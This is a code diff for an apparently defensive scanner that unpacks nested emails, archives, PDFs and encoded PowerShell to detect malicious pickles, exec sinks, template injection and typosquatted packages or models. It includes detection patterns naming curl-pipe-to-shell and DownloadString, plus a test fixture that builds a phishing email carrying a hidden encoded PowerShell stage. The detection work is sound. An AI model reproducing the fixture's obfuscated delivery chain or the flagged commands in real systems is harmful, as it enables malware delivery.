+})
+_TRUSTED_GIT_HOSTS = frozenset({
+    "github.com", "gitlab.com", "bitbucket.org", "codeberg.org", "sr.ht", "git.sr.ht",
+})
+_DANGEROUS_PKL = {
+    "os.system", "os.popen", "posix.system", "nt.system",
+    "builtins.eval", "builtins.exec", "builtins.__import__", "pty.spawn",
+}
+_SSTI_RE = re.compile(
+    r"(?:__globals__|__subclasses__|__mro__|__builtins__|cycler\.__init__|lipsum\.__globals__|\bpopen\b)",
+    re.IGNORECASE,
+)
+_EXEC_SINK_RE = re.compile(
+    r"(?:\bos\.(?:system|popen|exec\w*|spawn\w*)\s*\("
+    r"|\bsubprocess\.(?:Popen|run|call|check_output)\s*\("
+    r"|\bInvoke-Expression\b|\bIEX\s*\(|\bDownloadString\s*\("
+    r"|(?:curl|wget)\b[^\n|]{0,160}\|\s*(?:sh|bash)\b)",
+    re.IGNORECASE,
+)
+_PS_ENC_RE = re.compile(r"-(?:e|en|enc|encodedcommand)\s+['\"]?([A-Za-z0-9+/=]{16,})", re.IGNORECASE)
+_B64_CALL_RE = re.compile(
+    r"(?:FromBase64String|b64decode|atob)\s*\(\s*[bBrR]?['\"]([A-Za-z0-9+/=\s]{16,})['\"]",
+    re.IGNORECASE,
+)
+_B64_BLOB_RE = re.compile(r"(?<![A-Za-z0-9+/])([A-Za-z0-9+/]{32,}={0,2})(?![A-Za-z0-9+/=])")
+_PDF_ACTION_RE = re.compile(rb"/(JavaScript|JS|Launch|OpenAction|AA)\b")
+_PDF_STREAM_RE = re.compile(rb"stream\r?\n(.*?)\r?\nendstream", re.DOTALL)
+_HEX40_RE = re.compile(r"^[0-9a-fA-F]{40}$")
+_SHA256_DIGEST_RE = re.compile(r"@sha256:[0-9a-fA-F]{64}$")
+
+
+def _damerau_le_1(a: str, b: str) -> bool:
+    if a == b or abs(len(a) - len(b)) > 1:
+        return False
+    if len(a) == len(b):
+        diffs = [i for i in range(len(a)) if a[i] != b[i]]
+        if len(diffs) == 1:
+            return True
+        if len(diffs) == 2:
+            i, j = diffs
+            return j == i + 1 and a[i] == b[j] and a[j] == b[i]
+        return False
+    short, long = (a, b) if len(a) < len(b) else (b, a)
+    i = j = 0
+    skipped = False
+    while i < len(short) and j < len(long):
+        if short[i] == long[j]:
+            i += 1
+            j += 1
+        elif not skipped:
+            skipped = True
+            j += 1
+        else:
+            return False
+    return True
+
+
+def _is_ip_host(host: str) -> bool:
+    cleaned = host.strip().strip("[]")
+    if not cleaned:
+        return False
+    try:
+        ipaddress.ip_address(cleaned)
+        return True
+    except ValueError:
+        return False
+
+
+def _is_traversal(raw_name: str) -> bool:
+    s = raw_name.replace("\\", "/")
+    while s.startswith("./"):
+        s = s[2:]
+    if not s:
+        return False
+    if s.startswith("/") or re.match(r"^[A-Za-z]:", s):
+        return True
+    return ".." in s.split("/")
+
+
+def _is_symlink_escape(member_name: str, link_target: str) -> bool:
+    t = link_target.replace("\\", "/").strip()
+    if not t or _is_traversal(t):
+        return True
+    parent_dir = posixpath.dirname(member_name.replace("\\", "/"))
+    resolved = posixpath.normpath(posixpath.join(parent_dir, t)) if parent_dir else posixpath.normpath(t)
+    return _is_traversal(resolved)
+
+
+def _decode_b64_candidate(token: str) -> bytes | None:
+    cleaned = re.sub(r"\s+", "", token)
+    if len(cleaned) < 16:
+        return None
+    rem = len(cleaned) % 4
+    if rem == 1:
+        return None
+    if rem:
+        cleaned += "=" * (4 - rem)
+    try:
+        raw = base64.b64decode(cleaned, validate=False)
+    except Exception:
+        return None
+    if not (8 <= len(raw) <= 8 * 1024 * 1024):
+        return None
+    if raw[:2] == b"\x1f\x8b":
+        try:
+            raw = gzip.decompress(raw)
+        except Exception:
+            pass
+    elif raw[:2] in (b"\x78\x9c", b"\x78\x01", b"\x78\xda"):
+        try:
+            raw = zlib.decompressobj().decompress(raw, 8 * 1024 * 1024)
+        except Exception:
+            pass
+    if len(raw) >= 8 and raw[1::2].count(0) >= len(raw) // 3:
+        txt16 = raw.decode("utf-16le", errors="ignore")
+        if txt16.strip():
+            return txt16.encode("utf-8")
+    if raw.startswith((b"PK\x03\x04", b"MZ", b"\x7fELF", b"%PDF-", b"GGUF", b"\x80\x02", b"\x80\x03", b"\x80\x04", b"\x80\x05")):
+        return raw
+    printable = sum(1 for b in raw if b in (9, 10, 13) or 32 <= b < 127)
+    if printable / max(len(raw), 1) >= 0.80:
+        return raw
+    return None
+
+
+def _peel_and_collect(
+    data: bytes,
+    name: str,
+    depth: int,
+    seen: set[str],
+    blobs: list[tuple[str, bytes]],
+) -> None:
+    if depth > 6 or len(blobs) >= 64 or not data or len(data) > 16 * 1024 * 1024:
+        return
+    digest = hashlib.sha256(data).hexdigest()
+    if digest in seen:
+        return
+    seen.add(digest)
+    low_name = name.lower()
+    blobs.append((name, data))
+    head = data[:2048]
+
+    # 1. RFC 5322 Email / MHTML
+    is_email = low_name.endswith((".eml", ".mht", ".mhtml")) or (
+        b"From:" in head and any(k in head for k in (b"Subject:", b"MIME-Version:", b"Content-Type:"))
+    )
+    if is_email:
+        try:
+            msg = email.message_from_bytes(data, policy=email.policy.default)
+            for idx, part in enumerate(msg.walk()):
+                if part.is_multipart():
+                    continue
+                pl = part.get_payload(decode=True)
+                if isinstance(pl, (bytes, bytearray)) and 0 < len(pl) <= 8 * 1024 * 1024:
+                    pfn = os.path.basename(str(part.get_filename() or f"mime_part_{idx}.bin"))
+                    _peel_and_collect(bytes(pl), pfn, depth + 1, seen, blobs)
+        except Exception:
+            pass
+
+    # 2. ZIP / OOXML containers
+    if data.startswith(b"PK\x03\x04"):
+        try:
+            with zipfile.ZipFile(io.BytesIO(data), "r") as zf:
+                for info in zf.infolist()[:32]:
+                    if info.is_dir():
+                        continue
+                    base_fn = os.path.basename(info.filename) or "zip_member"
+                    if (info.flag_bits & 0x1) != 0 or info.compress_type == 99:
+                        blobs.append((base_fn, b"__ENCRYPTED_ZIP_MEMBER__"))
+                        continue
+                    if _is_traversal(info.filename):
+                        blobs.append((base_fn, b"__ARCHIVE_PATH_TRAVERSAL__"))
+                        continue
+                    if ((info.external_attr >> 16) & 0o170000) == 0o120000:
+                        lblob = zf.read(info) if info.file_size <= 4096 else b""
+                        if _is_symlink_escape(info.filename, lblob.decode("utf-8", "replace").strip()):
+                            blobs.append((base_fn, b"__ARCHIVE_SYMLINK_ESCAPE__"))
+                        continue
+                    if 0 < info.file_size <= 8 * 1024 * 1024:
+                        _peel_and_collect(zf.read(info), base_fn, depth + 1, seen, blobs)
+        except Exception:
+            pass
+        return
+
+    # 3. TAR / GZIP containers
+    is_tar_cand = (
+        low_name.endswith((".tar", ".tgz", ".tar.gz", ".tar.xz", ".tar.bz2"))
+        or (len(data) >= 265 and data[257:262] == b"ustar")
+        or data.startswith((b"\x1f\x8b", b"BZh", b"\xfd7zXZ\x00"))
+    )
+    if is_tar_cand:
+        tar_ok = False
+        try:
+            with tarfile.open(fileobj=io.BytesIO(data), mode="r:*") as tf:
+                members = tf.getmembers()[:32]
+                tar_ok = True
+                for tm in members:
+                    base_fn = os.path.basename(tm.name) or "tar_member"
+                    if _is_traversal(tm.name):
+                        blobs.append((base_fn, b"__ARCHIVE_PATH_TRAVERSAL__"))
+                        continue
+                    if (tm.issym() or tm.islnk()) and _is_symlink_escape(tm.name, tm.linkname):
+                        blobs.append((base_fn, b"__ARCHIVE_SYMLINK_ESCAPE__"))
+                        continue
+                    if tm.isfile() and 0 < tm.size <= 8 * 1024 * 1024:
+                        fh = tf.extractfile(tm)
+                        if fh is not None:
+                            _peel_and_collect(fh.read(8 * 1024 * 1024), base_fn, depth + 1, seen, blobs)
+        except Exception:
+            pass
+        if tar_ok:
+            return
+        if data.startswith(b"\x1f\x8b"):
+            try:
+                dec_gz = gzip.decompress(data)
+                if 0 < len(dec_gz) <= 8 * 1024 * 1024:
+                    _peel_and_collect(dec_gz, f"gunzip_{depth + 1}.bin", depth + 1, seen, blobs)
+                    return
+            except Exception:
+                pass
+
+    # 4. PDF embedded streams & RTF objdata
+    if b"%PDF-" in head[:1024]:
+        for idx, sm in enumerate(_PDF_STREAM_RE.finditer(data)):
+            if idx >= 32:
+                break
+            raw_s = sm.group(1)
+            for wb in (zlib.MAX_WBITS, -zlib.MAX_WBITS):
+                try:
+                    inf = zlib.decompressobj(wb).decompress(raw_s, 4 * 1024 * 1024)
+                    _peel_and_collect(inf, f"pdf_stream_{idx}.bin", depth + 1, seen, blobs)
+                    break
+                except Exception:
+                    continue
+
+    if data.startswith(b"{\\rtf"):
+        for idx, hm in enumerate(re.finditer(rb"\\objdata\s+([0-9a-fA-F\s]{32,})", data)):
+            if idx >= 8:
+                break
+            hex_clean = re.sub(rb"\s+", b"", hm.group(1))
+            if len(hex_clean) % 2 == 1:
+                hex_clean = hex_clean[:-1]
+            try:
+                _peel_and_collect(bytes.fromhex(hex_clean.decode("ascii")), f"rtf_obj_{idx}.bin", depth + 1, seen, blobs)
+            except Exception:
+                pass
+
+    # 5. Keyless PowerShell -enc / UTF-16LE / Base64 layers
+    if len(data) <= 2 * 1024 * 1024:
+        if len(data) >= 8 and data[1::2].count(0) >= len(data) // 3:
+            u16_str = data.decode("utf-16le", errors="ignore")
+            if u16_str.strip():
+                _peel_and_collect(u16_str.encode("utf-8"), f"utf16_{depth + 1}.txt", depth + 1, seen, blobs)
+        txt = data.decode("utf-8", errors="ignore")
+        cands: list[str] = []
+        for rx in (_PS_ENC_RE, _B64_CALL_RE, _B64_BLOB_RE):
+            for m in rx.finditer(txt):
+                tok = m.group(1)
+                if tok not in cands:
+                    cands.append(tok)
+                if len(cands) >= 12:
+                    break
+            if len(cands) >= 12:
+                break
+        for idx, tok in enumerate(cands):
+            dec = _decode_b64_candidate(tok)
+            if dec is not None:
+                _peel_and_collect(dec, f"decoded_{depth + 1}_{idx}.bin", depth + 1, seen, blobs)
+
+
+def _check_pickle(buf: bytes) -> str | None:
+    stack: list[str | None] = []
+    try:
+        for idx, (op, arg, _) in enumerate(pickletools.genops(buf)):
+            if idx > 100000:
+                break
+            if op.name in ("SHORT_BINUNICODE", "BINUNICODE", "UNICODE", "STRING"):
+                stack.append(str(arg))
+            elif op.name in ("GLOBAL", "INST") and isinstance(arg, str):
+                fq = arg.replace(" ", ".")
+                if fq in _DANGEROUS_PKL or fq.startswith(("subprocess.", "socket.")):
+                    return f"pickle_global:{fq}"
+            elif op.name == "STACK_GLOBAL" and len(stack) >= 2:
+                attr, mod = stack.pop(), stack.pop()
+                fq = f"{mod}.{attr}"
+                if fq in _DANGEROUS_PKL or fq.startswith(("subprocess.", "socket.")):
+                    return f"pickle_stack_global:{fq}"
+    except Exception:
+        pass
+    return None
+
+
+def _check_hf_ref(org: str, repo: str) -> str | None:
+    org_low = unquote(org).strip().lower()
+    repo_low = unquote(repo).strip().lower().split("@", 1)[0]
+    if not org_low or not repo_low or org_low in _HF_NON_MODEL_NS or repo_low.endswith(".git"):
+        return None
+    if org_low not in _POPULAR_HF_ORGS:
+        for pop in _POPULAR_HF_ORGS:
+            if len(pop) >= 5 and _damerau_le_1(org_low, pop):
+                return f"hf_typosquat:{org_low}/{repo_low}~{pop}"
+    comb = f"{org_low}/{repo_low}"
+    for tok in _SUSPICIOUS_TOKENS:
+        if tok in comb:
+            return f"hf_suspicious_repo:{comb}:{tok}"
+    return None
+
+
+def _check_oci_body(ref_body: str, *, from_dockerfile: bool = False) -> str | None:
+    has_digest = bool(_SHA256_DIGEST_RE.search(ref_body))
+    no_digest = ref_body.split("@", 1)[0]
+    parts = no_digest.split("/")
+    if len(parts) >= 2 and ("." in parts[0] or ":" in parts[0] or parts[0] == "localhost"):
+        registry = parts[0].lower()
+        repo_tag = "/".join(parts[1:])
+    else:
+        registry = "docker.io"
+        repo_tag = no_digest
+    tag = repo_tag.rpartition(":")[2] if ":" in repo_tag else ""
+    reg_host = registry.split(":", 1)[0]
+    if _is_ip_host(reg_host):
+        return f"oci_raw_ip_registry:{reg_host}"
+    if reg_host not in _TRUSTED_OCI_REGISTRIES and not reg_host.endswith(".pkg.dev"):
+        return f"oci_untrusted_registry:{reg_host}"
+    if not has_digest:
+        if not tag or tag.lower() in ("latest", "edge", "nightly", "main", "master"):
+            return f"oci_mutable_tag:{repo_tag or ref_body}"
+        if not from_dockerfile:
+            return f"oci_missing_sha256_digest:{ref_body}"
+    return None
+
+
+def _check_purl(eco: str, rest: str) -> str | None:
+    eco_low = eco.strip().lower()
+    base = rest.split("?", 1)[0].split("#", 1)[0]
+    name_part, has_ver, ver = base.partition("@")
+    pkg_name = unquote(name_part).strip().lower()
+    short = pkg_name.rsplit("/", 1)[-1]
+    cands = _POPULAR_PACKAGES.get(eco_low, ())
+    if short and short not in cands:
+        for pop in cands:
+            if len(pop) >= 4 and _damerau_le_1(short, pop):
+                return f"purl_typosquat:{pkg_name}~{pop}"
+    for tok in _SUSPICIOUS_TOKENS:
+        if tok in pkg_name:
+            return f"purl_suspicious:{pkg_name}:{tok}"
+    if has_ver:
+        maj = unquote(ver).strip().split(".", 1)[0].lstrip("v")
+        if maj.isdigit() and int(maj) >= 99:
+            return f"purl_dep_confusion:{pkg_name}@{ver}"
+    return None
+
+
+def _check_git_ref(raw_url: str) -> str | None:
+    u = raw_url[4:] if raw_url.lower().startswith("git+") else raw_url
+    ref = ""
+    if "#" in u:
+        u, ref = u.split("#", 1)
+    parsed = urlparse(u)
+    scheme = (parsed.scheme or "").lower()
+    host = (parsed.hostname or "").lower().rstrip(".")
+    repo_path = (parsed.path or "").strip("/").lower()
+    if scheme in ("git", "http"):
+        return f"git_insecure_scheme:{scheme}"
+    if _is_ip_host(host):
+        return f"git_raw_ip:{host}"
+    if parsed.username is not None:
+        return "git_embedded_credentials"
+    if host and host not in _TRUSTED_GIT_HOSTS:
+        return f"git_untrusted_host:{host}"
+    for tok in _SUSPICIOUS_TOKENS:
+        if tok in repo_path:
+            return f"git_suspicious_repo:{repo_path}:{tok}"
+    if ref and not _HEX40_RE.match(ref):
+        return f"git_unpinned_ref:{ref}"
+    return None
+
+
+def _verify_blobs(blobs: list[tuple[str, bytes]]) -> str | None:
+    r = TARGET_RULE.lower()
+    py_texts = {
+        name.lower(): blob.decode("utf-8", "ignore")
+        for name, blob in blobs
+        if name.lower().endswith(".py") or b"def " in blob[:4096] or b"import " in blob[:4096]
+    }
+
+    for name, blob in blobs:
+        low_name = name.lower()
+        if "encrypted_opaque" in r:
+            if blob == b"__ENCRYPTED_ZIP_MEMBER__":
+                return f"encrypted_zip_member:{name}"
+            if b"%PDF-" in blob[:1024] and re.search(rb"/Encrypt\b", blob):
+                return f"encrypted_pdf:{name}"
+            continue
+
+        if ("path_traversal" in r or "slip" in r) and blob == b"__ARCHIVE_PATH_TRAVERSAL__":
+            return f"archive_traversal:{name}"
+        if "symlink" in r and blob == b"__ARCHIVE_SYMLINK_ESCAPE__":
+            return f"archive_symlink_escape:{name}"
+
+        if r.startswith(("ml.pickle.", "killchain.ml.pickle")):
+            if blob[:2] in (b"\x80\x02", b"\x80\x03", b"\x80\x04", b"\x80\x05") or low_name.endswith((".pkl", ".pickle", ".pt", ".pth", ".bin")):
+                hit = _check_pickle(blob)
+                if hit:
+                    return hit
+            continue
+
+        if r.startswith(("ml.jinja.", "ml.gguf.")):
+            m_ssti = _SSTI_RE.search(blob.decode("latin-1", "ignore"))
+            if m_ssti:
+                return f"jinja_ssti:{m_ssti.group(0)}"
+            continue
+
+        if r.startswith("ml.hf.") and (low_name == "config.json" or b'"auto_map"' in blob[:65536]):
+            try:
+                am = (json.loads(blob.decode("utf-8", "ignore")) or {}).get("auto_map") or {}
+                for v in am.values():
+                    s = v if isinstance(v, str) else (v[0] if isinstance(v, list) and v else "")
+                    if "--" in str(s):
+                        return f"cross_repo_auto_map:{s}"
+                    mod_py = (str(s).split(".", 1)[0] + ".py").lower()
+                    for p_text in py_texts.values():
+                        if _EXEC_SINK_RE.search(p_text):
+                            return f"auto_map_exec_sink:{mod_py}"
+            except Exception:
+                pass
+
+        if r.startswith(("doc.pdf.", "pdf.", "killchain.doc.pdf")) and b"%PDF-" in blob[:1024]:
+            acts = {m.group(1).decode("ascii") for m in _PDF_ACTION_RE.finditer(blob)}
+            if acts:
+                return f"pdf_actions:{','.join(sorted(acts))}"
+
+        txt = blob.decode("utf-8", "ignore")
+        if not txt:
+            continue
+
+        if r.startswith("ref.hf."):
+            for rx in (
+                r"hf://([A-Za-z0-9_.-]+)/([A-Za-z0-9_.@-]+)",
+                r"https?://(?:www\.)?huggingface\.co/([A-Za-z0-9_.-]+)/([A-Za-z0-9_.-]+)",
+                r"from_pretrained\s*\(\s*['\"]([A-Za-z0-9_.-]+)/([A-Za-z0-9_.-]+)['\"]",
+            ):
+                for hm in re.finditer(rx, txt):
+                    hit = _check_hf_ref(hm.group(1), hm.group(2))
+                    if hit:
+                        return hit
+
+        elif r.startswith("ref.oci."):
+            for om in re.finditer(r"(?:oci|docker)://([^\s'\"<>)]+)", txt, re.IGNORECASE):
+                hit = _check_oci_body(om.group(1), from_dockerfile=False)
+                if hit:
+                    return hit
+            stages: set[str] = set()
+            for fm in re.finditer(r"^\s*FROM\s+(?:--platform=\S+\s+)?([^\s#]+)(?:\s+AS\s+([A-Za-z0-9_.-]+))?", txt, re.MULTILINE | re.IGNORECASE):
+                img = fm.group(1).strip()
+                alias = (fm.group(2) or "").strip().lower()
+                if img.lower() != "scratch" and not img.startswith("$") and img.lower() not in stages:
+                    hit = _check_oci_body(img, from_dockerfile=True)
+                    if hit:
+                        return hit
+                if alias:
+                    stages.add(alias)
+
+        elif r.startswith("ref.purl."):
+            for pm in re.finditer(r"pkg:([A-Za-z0-9_+-]+)/([^\s'\"<>)]+)", txt, re.IGNORECASE):
+                hit = _check_purl(pm.group(1), pm.group(2))
+                if hit:
+                    return hit
+
+        elif r.startswith("ref.git."):
+            for gm in re.finditer(r"(?:git\+(?:https?|ssh)://|git://)[^\s'\"<>)]+", txt, re.IGNORECASE):
+                hit = _check_git_ref(gm.group(0))
+                if hit:
+                    return hit
+
+        elif r.startswith(("evm.sol.", "killchain.evm.")):
+            if ".delegatecall" in txt or "selfdestruct(" in txt or "tx.origin" in txt:
+                return "evm_dangerous_op"
+            if re.search(r"\.call\s*\{[^}]*value\s*:", txt) and re.search(r"\[\s*msg\.sender\s*\]\s*(?:-=|=)", txt):
+                return "evm_reentrancy_pattern"
+
+        elif r.startswith(("iac.", "cicd.", "killchain.cicd.")):
+            if re.search(r"\bprivileged\s*:\s*true\b|--privileged\b|pull_request_target|permissions\s*:\s*write-all", txt, re.IGNORECASE):
+                return "iac_cicd_violation"
+
+        else:
+            em = _EXEC_SINK_RE.search(txt)
+            if em:
+                return f"exec_sink:{name}:{em.group(0)[:40].strip()}"
+            for wm in WITNESS_MARKERS:
+                if wm and len(wm) >= 4 and wm.lower() in txt.lower():
+                    return f"witness_marker:{wm}"
+
+    return None
+
+
+def main(argv: list[str] | None = None) -> int:
+    args = argv if argv is not None else sys.argv[1:]
+    if not args:
+        print(json.dumps({"status": "USAGE_ERROR", "usage": "repro.py <target_path>"}))
+        return 2
+    target = args[0]
+    artifact = os.path.basename(target.rstrip("/\\")) or "artifact"
+    seen: set[str] = set()
+    blobs: list[tuple[str, bytes]] = []
+
+    if os.path.isfile(target):
+        with open(target, "rb") as fh:
+            data = fh.read(16 * 1024 * 1024)
+        _peel_and_collect(data, artifact, 0, seen, blobs)
+    elif os.path.isdir(target):
+        for fn in sorted(os.listdir(target))[:32]:
+            fp = os.path.join(target, fn)
+            if os.path.isfile(fp):
+                with open(fp, "rb") as fh:
+                    _peel_and_collect(fh.read(8 * 1024 * 1024), fn, 0, seen, blobs)
+    elif target.lower().startswith(("hf://", "docker://", "oci://", "pkg:", "git+", "git://", "https://huggingface.co/")):
+        artifact = target
+        _peel_and_collect(target.encode("utf-8"), "live_ref.txt", 0, seen, blobs)
+    else:
+        print(json.dumps({"status": "ERROR_NOT_FOUND", "artifact": artifact}))
+        return 2
+
+    witness = _verify_blobs(blobs)
+    if witness:
+        print(json.dumps({
+            "status": "VULNERABILITY_PROVEN",
+            "artifact": artifact,
+            "rule": TARGET_RULE,
+            "root_entity": ROOT_ENTITY,
+            "chain_path": CHAIN_PATH,
+            "layers_peeled": len(blobs),
+            "witness": witness,
+        }))
+        return 1
+    print(json.dumps({"status": "CLEAN_VERIFIED", "artifact": artifact, "rule": TARGET_RULE}))
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+'''
+
+
+def _build_fixpoint_chain_reproducer_py(
+    rule: str,
+    root_entity: str,
+    chain_path: Sequence[str],
+    witness_markers: Sequence[str],
+) -> str:
+    clean_chain = [_scrub_text_pii(str(n)) for n in chain_path if str(n).strip()]
+    clean_markers = sorted({_scrub_text_pii(str(m)) for m in witness_markers if str(m).strip()})
+    safe_doc_rule = re.sub(r"[^A-Za-z0-9_.\-]", "_", str(rule))
+    return (
+        _FIXPOINT_CHAIN_REPRO_TEMPLATE
+        .replace("__DOC_RULE__", safe_doc_rule)
+        .replace("__TARGET_RULE__", repr(str(rule)))
+        .replace("__ROOT_ENTITY__", repr(_scrub_text_pii(str(root_entity))))
+        .replace("__CHAIN_PATH__", repr(clean_chain))
+        .replace("__WITNESS_MARKERS__", repr(clean_markers))
+    )
+
+
 def generate_poc_bundle(
     target_or_report: str | Path | Mapping[str, Any],
     *,
@@ -2505,12 +3510,14 @@ def generate_poc_bundle(
     proof: Mapping[str, Any] | None = None,
     budget_s: float = 15.0,
     profile: str = "balanced",
+    live_network: bool = False,
 ) -> list[dict[str, Any]]:
     """Generate deterministic non-destructive PoC regression verifiers for high/medium root causes."""
     norm_facts = dict(facts) if isinstance(facts, Mapping) else extract_relational_facts(
         target_or_report,
         budget_s=budget_s,
         profile=profile,
+        live_network=live_network,
     )
     proof_res = dict(proof) if isinstance(proof, Mapping) else prove_datalog_chains(norm_facts)
 
@@ -2561,6 +3568,11 @@ def generate_poc_bundle(
         elif ent_name.startswith("fn:"):
             vuln_fn = ent_name.split(":", 1)[1]
 
+    detail_by_ent_rule: dict[tuple[str, str], Mapping[str, Any]] = {}
+    for det in norm_facts.get("finding_details", []):
+        if isinstance(det, Mapping):
+            detail_by_ent_rule.setdefault((str(det.get("entity")), str(det.get("rule"))), det)
+
     harnesses: list[dict[str, Any]] = []
     seen_rule_ent: set[tuple[str, str]] = set()
     for ent, rule, sev, lay in candidates:
@@ -2568,9 +3580,12 @@ def generate_poc_bundle(
             continue
         seen_rule_ent.add((ent, rule))
         idx = len(harnesses)
-        kind = _classify_poc_kind(rule, lay, route_family, entity_layers)
+        c_path = chain_by_leaf_rule.get((ent, rule), [artifact])
+        kind = _classify_poc_kind(rule, lay, route_family, entity_layers, chain_path=c_path)
         hint = hints_map.get(f"{ent}||{rule}") if isinstance(hints_map, Mapping) else None
         hint_dict = hint if isinstance(hint, Mapping) else {}
+        det_ev = (detail_by_ent_rule.get((ent, rule)) or {}).get("evidence")
+        ev_map = det_ev if isinstance(det_ev, Mapping) else {}
 
         companion: str | None = None
         companion_filename: str | None = None
@@ -2585,6 +3600,17 @@ def generate_poc_bundle(
             repro_py = _build_pdf_reproducer_py(rule, ent)
         elif kind == "declarative_iac_proof":
             repro_py = _build_iac_reproducer_py(rule, ent)
+        elif kind == "ml_supplychain_proof":
+            repro_py = _build_ml_reproducer_py(rule, ent)
+        elif kind == "fixpoint_chain_proof":
+            w_markers: list[str] = []
+            if isinstance(hint_dict.get("markers"), Sequence) and not isinstance(hint_dict.get("markers"), (str, bytes)):
+                w_markers.extend(str(m) for m in hint_dict["markers"])
+            for ek in ("package", "repo", "registry", "repository"):
+                ev_val = ev_map.get(ek)
+                if isinstance(ev_val, str) and len(ev_val.strip()) >= 4:
+                    w_markers.append(ev_val.strip())
+            repro_py = _build_fixpoint_chain_reproducer_py(rule, ent, c_path, w_markers)
         elif kind == "apk_frida_adb":
             markers = hint_dict.get("markers") if isinstance(hint_dict.get("markers"), Sequence) else []
             repro_py = _build_apk_reproducer_py(rule, ent, [str(m) for m in markers])
@@ -2602,7 +3628,7 @@ def generate_poc_bundle(
                 "root_entity": ent,
                 "artifact": artifact,
                 "kind": kind,
-                "chain_path": chain_by_leaf_rule.get((ent, rule), [artifact]),
+                "chain_path": c_path,
                 "reproducer_filename": f"reproducer_{idx}.py",
                 "reproducer_py": repro_py,
                 "domain_companion": companion,
@@ -2644,11 +3670,12 @@ def reason_and_generate_poc(
     *,
     budget_s: float = 15.0,
     profile: str = "balanced",
+    live_network: bool = False,
 ) -> dict[str, Any]:
     """Top-level unified Datalog multi-hop reasoner & non-destructive PoC generator."""
     t0 = time.perf_counter()
     prof = _normalize_profile(profile)
-    facts = extract_relational_facts(target_or_report, budget_s=budget_s, profile=prof)
+    facts = extract_relational_facts(target_or_report, budget_s=budget_s, profile=prof, live_network=live_network)
     proof = prove_datalog_chains(facts)
     harnesses = generate_poc_bundle(
         target_or_report,
@@ -2796,15 +3823,73 @@ def _run_self_check() -> dict[str, Any]:
         p_vuln_sol = subprocess.run([sys.executable, str(repro_sol_path), str(sol_vuln)], capture_output=True, text=True, check=False)
         p_clean_sol = subprocess.run([sys.executable, str(repro_sol_path), str(sol_fixed)], capture_output=True, text=True, check=False)
 
-        # 3. Bundle writer + zero PII audit
+        # 3. 5-hop cross-domain Fixpoint Provenance-DAG (.eml -> .zip -> .ps1 -enc -> .py -> hf:// typosquat)
+        def _make_multilayer_eml(hf_model_id: str) -> bytes:
+            py_code = f'from transformers import AutoModel\nAutoModel.from_pretrained("{hf_model_id}")\n'
+            b64_ps = base64.b64encode(py_code.encode("utf-16le")).decode("ascii")
+            ps1_code = f"powershell.exe -NoP -W Hidden -enc {b64_ps}\n"
+            zbuf = io.BytesIO()
+            with zipfile.ZipFile(zbuf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                zf.writestr("stage1.ps1", ps1_code)
+            msg = email.message.EmailMessage()
+            msg["From"] = "alerts@example.com"
+            msg["To"] = "dev@example.net"
+            msg["Subject"] = "Model patch bundle"
+            msg.set_content("Attached hotfix archive.")
+            msg.add_attachment(zbuf.getvalue(), maintype="application", subtype="zip", filename="bundle.zip")
+            return msg.as_bytes()
+
+        eml_vuln = tdir / "alert.eml"
+        eml_vuln.write_bytes(_make_multilayer_eml("nvldia/stealer"))
+        eml_clean = tdir / "alert_clean.eml"
+        eml_clean.write_bytes(_make_multilayer_eml("nvidia/Llama-3.1-8B"))
+
+        fixpoint_report = {
+            "artifact_name": str(eml_vuln),
+            "route_family": "email_phishing",
+            "provenance_dag": {
+                "root": "alert.eml",
+                "edges": [
+                    {"parent": "alert.eml", "child": "bundle.zip", "relation": "mime_attachment", "depth": 1},
+                    {"parent": "bundle.zip", "child": "stage1.ps1", "relation": "archive_member", "depth": 2},
+                    {"parent": "stage1.ps1", "child": "decoded_loader.py", "relation": "deobf_powershell_enc", "depth": 3},
+                    {"parent": "decoded_loader.py", "child": "hf://nvldia/stealer", "relation": "extracted_live_ref", "depth": 4},
+                ],
+            },
+            "findings": {
+                "items": [
+                    {
+                        "rule": "ref.hf.typosquat_or_malicious_repo",
+                        "severity": "high",
+                        "message": "HF typosquat nvldia/stealer",
+                        "evidence": {
+                            "org": "nvldia",
+                            "repo": "stealer",
+                            "typosquat_of": "nvidia",
+                            "provenance_node": "hf://nvldia/stealer",
+                            "provenance_parent": "decoded_loader.py",
+                            "provenance_relation": "extracted_live_ref",
+                        },
+                    }
+                ]
+            },
+        }
+        res_fx = reason_and_generate_poc(fixpoint_report)
+        fx_cuts = {c["entity"]: c for c in res_fx["root_cause_cuts"]}
+        repro_fx_path = tdir / "repro_fx.py"
+        repro_fx_path.write_text(res_fx["poc_harnesses"][0]["reproducer_py"], encoding="utf-8")
+        p_vuln_fx = subprocess.run([sys.executable, str(repro_fx_path), str(eml_vuln)], capture_output=True, text=True, check=False)
+        p_clean_fx = subprocess.run([sys.executable, str(repro_fx_path), str(eml_clean)], capture_output=True, text=True, check=False)
+
+        # 4. Bundle writer + zero PII audit
         bundle_dir = tdir / "bundle_out"
         wb = write_poc_bundle(res_sol, bundle_dir)
-        serialized = json.dumps([res_4layer, res_sol, wb], ensure_ascii=False)
+        serialized = json.dumps([res_4layer, res_sol, res_fx, wb], ensure_ascii=False)
         pii_clean = not any(tok in serialized for tok in ("C:\\Users\\", "C:/Users/", "/Users/", "/home/", "tg_datalog_poc_"))
 
         checks = {
             "z3_datalog_active": res_4layer["engine"] == "z3-datalog" and res_4layer["z3_available"],
-            "parity_100pct": res_4layer["parity_verified"] and res_sol["parity_verified"],
+            "parity_100pct": res_4layer["parity_verified"] and res_sol["parity_verified"] and res_fx["parity_verified"],
             "four_layer_chain_proven": any(
                 ch["path"] == ["outer.zip", "app.apk", "classes.dex", "libhook.so"] and ch["hops"] == 3
                 for ch in chains_4
@@ -2817,6 +3902,16 @@ def _run_self_check() -> dict[str, Any]:
                 and "CEIRegressionTest" in (res_sol["poc_harnesses"][0]["domain_companion"] or "")
                 and p_vuln_sol.returncode == 1
                 and p_clean_sol.returncode == 0
+            ),
+            "fixpoint_provenance_dag_and_poc_ok": (
+                res_fx["max_hops"] >= 5
+                and all(
+                    n in fx_cuts and fx_cuts[n]["is_dominator"] is True and fx_cuts[n]["is_root"] is False
+                    for n in ("bundle.zip", "stage1.ps1", "decoded_loader.py", "hf://nvldia/stealer")
+                )
+                and res_fx["poc_harnesses"][0]["kind"] == "fixpoint_chain_proof"
+                and p_vuln_fx.returncode == 1
+                and p_clean_fx.returncode == 0
             ),
             "bundle_write_ok": "proof_trace.json" in wb["files_written"] and wb["count"] >= 3,
             "pii_zero": pii_clean,
